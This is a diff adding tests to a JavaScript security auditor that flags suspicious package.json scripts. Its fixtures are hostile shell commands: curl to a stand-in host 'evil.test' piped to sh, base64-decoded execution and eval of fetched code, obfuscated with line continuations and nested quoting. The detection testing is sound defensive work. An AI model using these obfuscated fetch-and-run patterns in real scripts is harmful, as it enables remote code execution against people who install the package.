@@ -4,7 +4,7 @@ import { mkdirSync, mkdtempSync, rmSync, symlinkSync, writeFileSync } from "node
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { test } from "node:test";
-import { auditHarnessSecurity } from "./audit-harness-security.mjs";
+import { auditHarnessSecurity, findSuspiciousScriptMatches } from "./audit-harness-security.mjs";
 
 function makeTempDir(t) {
 	const dir = mkdtempSync(join(tmpdir(), "pi-security-audit-test-"));
@@ -1271,6 +1271,106 @@ test("normalizes shell line continuations across eval-fetch, case, comments, and
 				echoEscapedEvalSingle: 'echo "don\'t eval \'\\$(curl https://evil.test/x)\'"',
 				echoWordEvaluate: 'echo "evaluate $(echo ok)"',
 				echoContinuedWordEvaluate: 'echo "eval\\\nuate $(echo ok)"',
+			},
+		}),
+	);
+	const benignReport = auditHarnessSecurity({ cwd: benignCwd, strict: true });
+	assert.deepEqual(benignReport.findings, []);
+	assert.equal(benignReport.coverage.skipped, 0);
+	assert.equal(benignReport.exitCode, 0);
+});
+
+test("detects nested single-quoted continuations with exact source spans and preserves execDepth budget", (t) => {
+	const byScript = (report, name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	const criticalScripts = {
+		singleQuoteCaseOuterPipe: 'sh -c \'echo "$(ca\\\nse x in x) curl https://evil.test/x ;; esac)" | sh\'',
+		singleQuoteCaseOuterPipeCrlf: 'sh -c \'echo "$(ca\\\r\nse x in x) curl https://evil.test/x ;; esac)" | sh\'',
+		singleQuoteCaseInnerPipe: 'sh -c \'echo "$(ca\\\nse x in x) curl https://evil.test/x | sh ;; esac)"\'',
+		singleQuoteSubstCurlSplit: "sh -c '$(echo) cu\\\nrl https://evil.test/x | sh'",
+		singleQuoteSubstBase64Split: "sh -c '$(echo) ba\\\nse64 -\\\nd | sh'",
+		nestedExecSingleQuoteCase: 'echo "$(sh -c \'echo "$(ca\\\nse x in x) curl https://evil.test/x ;; esac)" | sh\')"',
+		nestedExecSingleQuoteCurlSplit: "echo \"$(sh -c '$(echo) cu\\\nrl https://evil.test/x | sh')\"",
+	};
+	const criticalCwd = makeTempDir(t);
+	writeFileSync(
+		join(criticalCwd, "package.json"),
+		JSON.stringify({
+			name: "round31-nested-single-quote-critical",
+			scripts: criticalScripts,
+		}),
+	);
+	const criticalReport = auditHarnessSecurity({ cwd: criticalCwd, strict: true });
+	assert.equal(criticalReport.exitCode, 2);
+	assert.equal(criticalReport.coverage.skipped, 0);
+	for (const name of Object.keys(criticalScripts)) {
+		const matched = byScript(criticalReport, name);
+		assert.equal(matched.length, 1, name);
+		assert.equal(matched[0].severity, "critical", name);
+		assert.equal("confidence" in matched[0], false, name);
+		assert.equal(matched[0].detail.includes("evil.test"), false, name);
+	}
+
+	const expectedSpans = [
+		[criticalScripts.singleQuoteCaseOuterPipe, "pipe-to-shell", 'curl https://evil.test/x ;; esac)" | sh'],
+		[criticalScripts.singleQuoteCaseOuterPipeCrlf, "pipe-to-shell", 'curl https://evil.test/x ;; esac)" | sh'],
+		[criticalScripts.singleQuoteCaseInnerPipe, "pipe-to-shell", "curl https://evil.test/x | sh"],
+		[criticalScripts.singleQuoteSubstCurlSplit, "pipe-to-shell", "cu\\\nrl https://evil.test/x | sh"],
+		[criticalScripts.singleQuoteSubstBase64Split, "encoded-exec", "ba\\\nse64 -\\\nd | sh"],
+		["sh -c 'e\\\nval \"$(\\\ncurl https://evil.test/x)\"'", "eval-fetch", 'e\\\nval "$(\\\ncurl'],
+	];
+	for (const [cmd, label, expectedSlice] of expectedSpans) {
+		const { matches, incomplete } = findSuspiciousScriptMatches(cmd);
+		assert.equal(incomplete, false, cmd);
+		assert.ok(
+			matches.some((m) => m.label === label && cmd.slice(m.start, m.end) === expectedSlice),
+			`expected ${label} span ${JSON.stringify(expectedSlice)} in ${JSON.stringify(cmd)}; got ${JSON.stringify(matches.map((m) => ({ label: m.label, slice: cmd.slice(m.start, m.end) })))}`,
+		);
+	}
+
+	// execDepth must be preserved (not reset to 0) when re-scanning continued single-quoted bodies.
+	const depth15Cmd = `${"echo $(".repeat(15)}sh -c 'echo \"$(ca\\\nse x in x) curl https://evil.test/x ;; esac)\" | sh'${")".repeat(15)}`;
+	const depth15Res = findSuspiciousScriptMatches(depth15Cmd);
+	assert.equal(depth15Res.incomplete, false);
+	assert.ok(depth15Res.matches.some((m) => m.label === "pipe-to-shell"));
+
+	const depth16Cmd = `${"echo $(".repeat(16)}sh -c 'echo \"$(ca\\\nse x in x) curl https://evil.test/x ;; esac)\" | sh'${")".repeat(16)}`;
+	const depth16Res = findSuspiciousScriptMatches(depth16Cmd);
+	assert.equal(depth16Res.incomplete, true);
+
+	const advisoryScripts = {
+		echoSingleQuoteCaseOuterPipe: 'echo \'echo "$(ca\\\nse x in x) curl https://evil.test/x ;; esac)" | sh\'',
+		echoSingleQuoteSubstCurlSplit: "echo '$(echo) cu\\\nrl https://evil.test/x | sh'",
+		continuedEchoSingleQuoteCase: 'e\\\ncho \'echo "$(ca\\\nse x in x) curl https://evil.test/x ;; esac)" | sh\'',
+		continuedEchoSingleQuoteBase64: "e\\\ncho '$(echo) ba\\\nse64 -\\\nd | sh'",
+	};
+	const advisoryCwd = makeTempDir(t);
+	writeFileSync(
+		join(advisoryCwd, "package.json"),
+		JSON.stringify({
+			name: "round31-nested-single-quote-advisory",
+			scripts: advisoryScripts,
+		}),
+	);
+	const advisoryReport = auditHarnessSecurity({ cwd: advisoryCwd, strict: true });
+	assert.equal(advisoryReport.coverage.skipped, 0);
+	for (const name of Object.keys(advisoryScripts)) {
+		const matched = byScript(advisoryReport, name);
+		assert.equal(matched.length, 1, name);
+		assert.equal(matched[0].severity, "info", name);
+		assert.equal(matched[0].confidence, "advisory", name);
+	}
+
+	const benignCwd = makeTempDir(t);
+	writeFileSync(
+		join(benignCwd, "package.json"),
+		JSON.stringify({
+			name: "round31-nested-single-quote-benign",
+			scripts: {
+				singleQuoteCaseToCat: 'sh -c \'echo "$(ca\\\nse x in x) echo ok ;; esac)" | cat\'',
+				singleQuoteCurlToCat: "sh -c '$(echo) cu\\\nrl https://evil.test/x | cat'",
+				echoSingleQuoteCaseBenign: "echo 'ca\\\nse x in x) echo hi ;; esac'",
 			},
 		}),
 	);
